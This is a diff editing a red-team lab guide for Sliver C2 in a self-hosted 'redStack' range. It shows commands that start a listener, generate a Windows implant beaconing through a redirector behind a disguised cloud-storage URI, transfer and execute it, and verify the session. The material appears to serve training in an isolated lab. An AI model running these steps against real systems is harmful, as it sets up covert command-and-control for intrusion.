@@ -26,8 +26,8 @@ Two ways to get a shell (pick one):
 
 | Method | How |
 | ------ | --- |
-| Via Guacamole | Click **Sliver C2 Server (SSH)** in the Guacamole portal |
-| From Windows workstation | Open MobaXterm > **redStack Lab** > **Sliver C2 Server (SSH)** |
+| Via Guacamole | Click **Sliver (SSH)** in the Guacamole portal |
+| From Windows workstation | Open MobaXterm > **redStack Lab** > **Sliver (SSH)** |
 
 > [!NOTE]
 > For a CLI-only experience from your host machine, SSH into Guacamole using your AWS key and use it as a jumpbox:
@@ -44,7 +44,7 @@ The Sliver daemon runs as a systemd service on boot. Connect with the Sliver cli
 sliver-client
 ```
 
-**On first login only**, import the pre-built C2 profile. Only needs to be done once per deployment — Sliver persists it in the database:
+**On first login only**, import the pre-built C2 profile. Only needs to be done once per deployment, Sliver persists it in the database:
 
 ```
 sliver > c2profiles import --file /home/admin/redstack-c2-profile.json --name redstack
@@ -62,11 +62,11 @@ sliver > http --lhost 0.0.0.0 --lport 80
 This binds a plain HTTP listener on port 80. The implant connects over HTTPS to the redirector; the redirector terminates SSL and forwards plain HTTP internally to Sliver on port 80.
 
 > [!WARNING]
-> SSL terminates at the Apache redirector. Sliver receives plain HTTP on port 80 internally. From the target's perspective the callback is encrypted because the URL remains `https://...`.
+> SSL terminates at the redirector. Sliver receives plain HTTP on port 80 internally. From the target's perspective the callback is encrypted because the URL remains `https://...`.
 
 **Checkpoint:** Sliver HTTP listener running on port 80.
 
-> **[IMAGE PLACEHOLDER]** — Screenshot of the Sliver console after `http --lhost 0.0.0.0 --lport 80` shows the listener confirmation banner and `[*] Starting HTTP listener` line. Confirms the listener is active.
+> **[IMAGE PLACEHOLDER]:** Screenshot of the Sliver console after `http --lhost 0.0.0.0 --lport 80` shows the listener confirmation banner and `[*] Starting HTTP listener` line. Confirms the listener is active.
 
 ---
 
@@ -78,13 +78,13 @@ sliver > generate --http https://<YOUR_DOMAIN>/cloud/storage/objects/ --os windo
 
 Replace `<YOUR_DOMAIN>` with your `redirector_domain` value from `terraform.tfvars`, or the redirector's public IP for closed/IP-only environments (`https://<REDIR_PUBLIC_IP>/cloud/storage/objects/`). The `/cloud/storage/objects/` prefix is stripped by the redirector before forwarding to Sliver.
 
-> **[GIF PLACEHOLDER]** — Terminal recording of the `generate` command running, showing the cross-compilation progress and final "implant saved to" line. ~20 seconds.
+> **[GIF PLACEHOLDER]:** Terminal recording of the `generate` command running, showing the cross-compilation progress and final "implant saved to" line. ~20 seconds.
 
 ---
 
 ## Step 4: Initial Beacon
 
-Transfer the implant to the Windows workstation. Run from PowerShell on the Windows workstation — the `sliver` hostname resolves via the local hosts file, so no IP is needed:
+Transfer the implant to the Windows workstation. Run from PowerShell on the Windows workstation, the `sliver` hostname resolves via the local hosts file, so no IP is needed:
 
 ```powershell
 scp admin@sliver:/tmp/implant.exe C:\Users\Administrator\Desktop\implant.exe
@@ -96,7 +96,7 @@ Execute the implant on the Windows workstation. A new session should appear in t
 
 **Checkpoint:** Sliver implant calling back through redirector.
 
-> **[IMAGE PLACEHOLDER]** — Screenshot of the Sliver console showing the `[*] Session #N` banner for the newly-arrived implant, with the Windows hostname and user displayed. The "first beacon" image.
+> **[IMAGE PLACEHOLDER]:** Screenshot of the Sliver console showing the `[*] Session #N` banner for the newly-arrived implant, with the Windows hostname and user displayed. The "first beacon" image.
 
 ---
 
@@ -123,12 +123,12 @@ Look for regular GET/POST requests to `/cloud/storage/objects/...`.
 
 **Checkpoint:** Sliver C2 operational through redirector URI prefix `/cloud/storage/objects/`.
 
-> **[GIF PLACEHOLDER]** — Split-pane recording: Sliver console on the left running `whoami` and `pwd`, redirector log on the right showing matching POST entries. ~15 seconds. Demonstrates the full callback path.
+> **[GIF PLACEHOLDER]:** Split-pane recording: Sliver console on the left running `whoami` and `pwd`, redirector log on the right showing matching POST entries. ~15 seconds. Demonstrates the full callback path.
 
 ---
 
 ## See Also
 
-- [[Apache-Redirector]] — redirector configuration and three-layer security model
-- [[Mythic-C2]], [[Havoc-C2]] — equivalent setups for other C2 frameworks
-- [[Troubleshooting]] — when callbacks don't arrive
+- [[Redirector]], redirector configuration and three-layer security model
+- [[Mythic]], [[Havoc]], equivalent setups for other C2 frameworks
+- [[Troubleshooting]], when callbacks don't arrive
